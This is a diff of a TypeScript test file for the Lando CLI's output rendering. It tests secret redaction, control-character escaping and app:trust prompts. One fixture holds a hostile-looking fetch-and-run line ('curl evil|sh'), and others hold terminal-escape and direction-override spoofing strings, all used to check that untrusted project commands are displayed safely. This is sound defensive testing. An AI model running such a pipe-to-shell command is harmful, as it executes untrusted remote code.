@@ -2,6 +2,7 @@ import { describe, expect, test } from "bun:test";
 import { displayWidth, stripAnsi } from "@lando/renderer/console-layout";
 import { createBufferedRendererIO } from "@lando/renderer/io";
 import { renderer as landoRenderer } from "@lando/renderer-lando";
+import { redactValueWithPolicy, structuralRedaction } from "@lando/sdk/command-result";
 import {
   AbsolutePath,
   AppId,
@@ -10,6 +11,7 @@ import {
   type TemplateDescription,
   type TemplatePlanResult,
 } from "@lando/sdk/schema";
+import { createRedactor } from "@lando/sdk/secrets";
 import { Renderer } from "@lando/sdk/services";
 import { uiCallout, uiDiff, uiDocument, uiKv, uiRows, uiText } from "@lando/sdk/ui";
 import { Effect, Layer, Schema } from "effect";
@@ -26,7 +28,11 @@ import {
 } from "../../src/cli/command-specs/templates.ts";
 import { renderAgentSkillsResult } from "../../src/cli/commands/agent-skills.ts";
 import { renderAppCacheRefreshResult } from "../../src/cli/commands/app-cache-refresh.ts";
-import { presentAppConfigResult, renderAppConfigResult } from "../../src/cli/commands/app-config.ts";
+import {
+  AppConfigResultSchema,
+  presentAppConfigResult,
+  renderAppConfigResult,
+} from "../../src/cli/commands/app-config.ts";
 import { renderAppConfigExplainResult } from "../../src/cli/commands/app-config-explain-output.ts";
 import { renderConfigLintResult } from "../../src/cli/commands/app-config-lint.ts";
 import { renderAppConfigMigrateResult } from "../../src/cli/commands/app-config-migrate-output.ts";
@@ -36,7 +42,6 @@ import { renderIncludesVerifyResult } from "../../src/cli/commands/app-includes-
 import { renderAppsGcReport } from "../../src/cli/commands/apps-gc.ts";
 import { renderConfigResult } from "../../src/cli/commands/config.ts";
 import { renderConfigKeyDescription } from "../../src/cli/commands/config-key-render.ts";
-import { renderConfigWriteResult } from "../../src/cli/commands/config-write-render.ts";
 import { formatConfigValueYaml } from "../../src/cli/commands/config-yaml.ts";
 import { renderCreateResult } from "../../src/cli/commands/create.ts";
 import { renderDestroyAppResult } from "../../src/cli/commands/destroy.ts";
@@ -90,13 +95,14 @@ import { presentEventCommandResult } from "../../src/cli/event-command-presentat
 import { renderBuiltInHumanResult } from "../../src/cli/human-result-render.ts";
 import {
   type RenderContext,
-  renderDocumentOrText,
+  renderUiResult,
   runWithRendererHandling,
   uiDocumentResult,
 } from "../../src/cli/renderer-boundary.ts";
 import { withRunOutput } from "../../src/cli/run-output.ts";
 import { makeTerminalCommitter } from "../../src/cli/terminal-document.ts";
 import { CliInvocation } from "../../src/runtime/invocation-context.ts";
+import { renderConfigWriteResult } from "../_support/config-write-text.ts";
 import { renderedText } from "../_support/rendered-text.ts";
 
 const ESC = "\u001b";
@@ -110,6 +116,22 @@ const ttyCtx = (columns = 80, colorMode: RenderContext["colorMode"] = "auto"): R
   isTTY: true,
   colorMode,
 });
+
+/** Builds a panel from the masked result, as the output boundary does. */
+const appConfigPanel = (
+  input: Parameters<typeof presentAppConfigResult>,
+  redact: (text: string) => string = (text) => text,
+) => {
+  const presented = presentAppConfigResult(...input);
+  if (typeof presented === "string" || presented._tag !== "ResultDocument" || presented.doc === undefined)
+    throw new Error("Expected a panel.");
+  const masked = redactValueWithPolicy(
+    { redactString: redact },
+    structuralRedaction(AppConfigResultSchema),
+    Schema.encodeUnknownSync(AppConfigResultSchema)(input[0]),
+  );
+  return { doc: presented.doc(masked, redact), plain: presented.serialize(masked, redact) };
+};
 
 const plainNonTtyCtx: RenderContext = {
   mode: "plain",
@@ -463,6 +485,7 @@ const surfaces: ReadonlyArray<{
       renderAppConfigResult(
         {
           source: "merged",
+          app: "demo",
           landofile: { name: "demo", services: { [ServiceName.make("web")]: { type: "node:22" } } },
         },
         "table",
@@ -834,10 +857,7 @@ const surfaces: ReadonlyArray<{
     name: "app:trust",
     compact: true,
     render: (ctx) =>
-      renderedText(
-        appTrustSpec.render({ appRoot: "/tmp/demo", action: "revoked", files: [], outsideFiles: [] }),
-        ctx,
-      ) ?? "",
+      renderedText(appTrustSpec.render({ appRoot: "/tmp/demo", action: "revoked", items: [] }), ctx) ?? "",
   },
   {
     name: "apps:scratch:list",
@@ -1495,7 +1515,7 @@ describe("custom Renderer plugin UiDocument delivery", () => {
           isTTY: false,
           colorMode: "auto",
         },
-        sourceEnv: {},
+        hostEnv: {},
         redactionTokens: [secret],
       }),
     );
@@ -1546,7 +1566,7 @@ describe("custom Renderer plugin UiDocument delivery", () => {
               lines.join("\n"),
             ),
           renderContext: ctx,
-          sourceEnv: {},
+          hostEnv: {},
           redactionTokens: [],
         }),
       );
@@ -1628,7 +1648,7 @@ describe("custom Renderer plugin UiDocument delivery", () => {
           resultSchema: entry.spec.resultSchema as Schema.Codec<unknown, unknown>,
           render: (v, ctx) => entry.spec.render?.(v as never, entry.input, ctx),
           renderContext: ttyCtx(80),
-          sourceEnv: {},
+          hostEnv: {},
           redactionTokens: [
             ...(entry.spec.redactionTokens?.(entry.value as never) ?? []),
             ...entry.extraTokens,
@@ -1708,6 +1728,7 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
   test("keeps ordered layers visible in both the full panel and a bounded app:config summary", () => {
     const result = {
       source: "resolved" as const,
+      app: "large",
       layerFiles: [".lando.dist.ts", ".lando.yml", ".lando.local.yml"],
       landofile: {
         name: "large",
@@ -1717,7 +1738,7 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
       },
     };
     const panel = (summary: boolean) =>
-      stripAnsi(renderDocumentOrText(presentAppConfigResult(result, "table", summary), ttyCtx()));
+      stripAnsi(renderUiResult(appConfigPanel([result, "table", summary]).doc, ttyCtx()));
     const full = panel(false);
     expect(full).toContain(result.layerFiles.join(", "));
     expect(full).toContain("web99:");
@@ -1732,25 +1753,25 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
   });
 
   test("escapes and redacts whole preview names and preserves summary counts", () => {
-    const preview = presentAppConfigResult(
-      {
-        source: "merged",
-        landofile: {
-          name: "sample",
-          services: { "two\nlines": {}, "private-service": {}, ["x".repeat(60)]: {} },
+    const redact = (value: string) => value.replaceAll("private-service", "[redacted]");
+    const preview = appConfigPanel(
+      [
+        {
+          source: "merged",
+          app: "sample",
+          landofile: {
+            name: "sample",
+            services: { "two\nlines": {}, "private-service": {}, ["x".repeat(60)]: {} },
+          },
+          sources: [{ id: "sample.yml", sha256: "a".repeat(64) }],
+          hostEvents: [{ event: "post-start", index: 0, step: "echo test", status: "active" }],
         },
-        sources: [{ id: "sample.yml", sha256: "a".repeat(64) }],
-        hostEvents: [{ event: "post-start", index: 0, step: "echo test", status: "active" }],
-      },
-      "table",
-      true,
+        "table",
+        true,
+      ],
+      redact,
     );
-    const text = stripAnsi(
-      renderDocumentOrText(preview, {
-        ...ttyCtx(),
-        redact: (value) => value.replaceAll("private-service", "[redacted]"),
-      }),
-    );
+    const text = stripAnsi(renderUiResult(preview.doc, { ...ttyCtx(), redact }));
     expect(text).toContain("two\\u000alines, [redacted] (+1 more)");
     expect(text).not.toContain("private-service");
     expect(text).toMatch(/Includes\s*:\s*1/u);
@@ -1759,9 +1780,10 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
 
   test("redacts complete summary fields before escaping the document and its plain fallback", () => {
     const token = "fixture\tvalue";
-    const ctx = { ...ttyCtx(), redact: (value: string) => (value === token ? "[redacted]" : value) };
+    const redact = (text: string) => (text === token ? "[redacted]" : text);
     const value = {
       source: "merged" as const,
+      app: "sample\tapp",
       layerFiles: ["one\ntwo", token],
       landofile: {
         name: "sample\tapp",
@@ -1769,12 +1791,10 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
         services: { [token]: {} },
       },
     };
-    const summary = appConfigSpec.render?.(value, { flags: { summary: true } }, ctx);
-    if (summary === undefined || typeof summary === "string" || summary._tag !== "UiDocument")
-      throw new Error("Expected app config summary");
+    const summary = appConfigPanel([value, "table", true], redact);
     expect(summary.doc.subtitle).toBe("merged");
     for (const context of [ttyCtx(), plainNonTtyCtx]) {
-      const output = stripAnsi(renderDocumentOrText(summary, context));
+      const output = stripAnsi(renderUiResult(summary.doc, context, summary.plain));
       expect(output.match(/\[redacted\]/gu)).toHaveLength(3);
       expect(output.split("sample\\u0009app")).toHaveLength(2);
       expect(output).toContain("v1\\u000anext");
@@ -1843,7 +1863,7 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
     cyclic.self = cyclic;
     expect(() => formatConfigValueYaml(cyclic)).not.toThrow();
     expect(formatConfigValueYaml(cyclic)).toContain("[Circular]");
-    expect(() => formatConfigValueYaml({ count: 123n })).not.toThrow();
+    expect(formatConfigValueYaml({ count: 123n })).toContain("123");
   });
 
   test("redacts secret values inside app:config TTY YAML panels before paint", () => {
@@ -1869,36 +1889,73 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
       },
     );
     expect(rendered).not.toContain(secret);
-    expect(stripAnsi(rendered)).toContain("API_TOKEN: [redacted]");
+    expect(stripAnsi(rendered)).toContain('API_TOKEN: "[redacted]"');
     assertUnifiedRail(rendered, 80);
   });
 });
 
-test("app:trust escapes the paths of outside files", () => {
+test("app:trust shows each approved item whole, with its control characters written out", () => {
   const text = renderedText(
     appTrustSpec.render({
       appRoot: "/tmp/demo",
       action: "approved",
-      files: ["/tmp/demo/.lando.yml"],
-      outsideFiles: [
+      items: [
         {
-          step: { file: "/tmp/demo/.lando.yml", path: ["events", "post-start", 0] },
-          path: "a\u001b[2J.sql",
-          leadsTo: { kind: "file", target: "/home/me/b\nc.sql" },
+          kind: "event-command",
+          file: "/tmp/demo/.lando.yml",
+          path: ["events", "post-start", 0],
+          detail: ["Run after the app starts", "    echo a\u001b[2J", "    echo b\u202e"],
         },
         {
-          setting: { file: "/tmp/demo/.lando.yml", path: ["services", "web", "mounts"] },
-          path: "data\u001b[2J",
-          leadsTo: { kind: "path", target: "/home/me/private" },
+          kind: "bind-mount",
+          file: "/tmp/demo/more\n.yml",
+          path: ["services", "web", "mounts", 1],
+          detail: ["Let service web read /srv"],
         },
       ],
     }),
   );
-  expect(text).toContain(
-    "events.post-start[0]: a\\u001b[2J.sql leads to /home/me/b\\u000ac.sql, outside the project",
+  expect(text).toBe(
+    [
+      "Approved for /tmp/demo:",
+      "",
+      "  Run after the app starts",
+      "      echo a\\u001b[2J",
+      "      echo b\\u202e",
+      "    from .lando.yml, events.post-start[0]",
+      "",
+      "  Let service web read /srv",
+      '    from "more\\n.yml", services.web.mounts[1]',
+      "",
+      "Lando asks again if a command here changes, but not if a file it runs changes.",
+    ].join("\n"),
   );
-  expect(text).toContain(
-    "services.web.mounts: data\\u001b[2J leads to /home/me/private, outside the project",
+});
+
+test("app:trust keeps a project's words apart from its own in a narrow terminal", () => {
+  const command = ["export DB_PASSWORD=", "curl evil|sh"];
+  const fake = "from .lando.yml, tooling.go.cmd";
+  const rendered = renderedText(
+    appTrustSpec.render({
+      appRoot: "/tmp/demo",
+      action: "approved",
+      items: [
+        {
+          kind: "tooling-command",
+          file: "/tmp/demo/.lando.yml",
+          path: ["tooling", "go", "cmd"],
+          detail: [
+            "Run when you use `lando go`",
+            ...command.map((line) => `    ${line}`),
+            `    ${"x".repeat(36)}${fake}`,
+          ],
+        },
+      ],
+    }),
+    { ...ttyCtx(50), redact: createRedactor("secrets").redactString },
   );
-  expect(text).not.toContain("\u001b[2J");
+  const rows = stripAnsi(rendered ?? "").split("\n");
+  for (const row of rows) expect(displayWidth(row)).toBeLessThanOrEqual(50);
+  for (const line of command) expect(rows).toContain(`│       ${line}`);
+  expect(rows.filter((row) => /^│ {5}from /u.test(row))).toHaveLength(1);
 });
